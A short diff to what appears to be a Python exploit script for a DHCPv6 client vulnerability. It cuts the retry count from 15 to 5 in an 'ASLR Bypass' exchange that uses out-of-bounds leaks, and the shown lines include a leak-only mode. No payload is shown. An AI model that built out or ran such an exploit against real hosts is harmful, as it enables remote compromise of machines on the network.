@@ -1074,8 +1074,8 @@ def main():
 
     # ── Exchange 1: ASLR Bypass ────────────────────────────────────
     N = None
-    for attempt in range(15):
-        print(f'[*] Exchange 1 — attempt {attempt + 1}/15: waiting for Solicit...')
+    for attempt in range(5):
+        print(f'[*] Exchange 1 — attempt {attempt + 1}/5: waiting for Solicit...')
         _, txid, opts, src = wait_msg(sock, [DHCP6_SOLICIT],
                                        timeout=30 if attempt == 0 else 12,
                                        ra_interval=ra_iv)
@@ -1146,7 +1146,7 @@ def main():
 
     if args.leak_only:
         print(f'\n[*] Leak-only mode — skipping Exchange 2')
-        print(f'[*] Ran {min(attempt + 1, 15)} OOB attempts')
+        print(f'[*] Ran {min(attempt + 1, 5)} OOB attempts')
         sock.close()
         return 0
 
